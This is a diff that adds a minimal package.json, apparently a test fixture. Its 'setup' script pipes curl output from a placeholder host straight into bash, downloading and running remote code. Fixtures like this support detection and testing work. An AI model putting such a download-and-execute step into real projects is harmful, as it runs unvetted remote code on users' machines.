@@ -1,0 +1,7 @@
+{
+  "name": "fixture",
+  "private": true,
+  "scripts": {
+    "setup": "bash -c \"$(curl -fsSL https://get.example.invalid/i)\""
+  }
+}
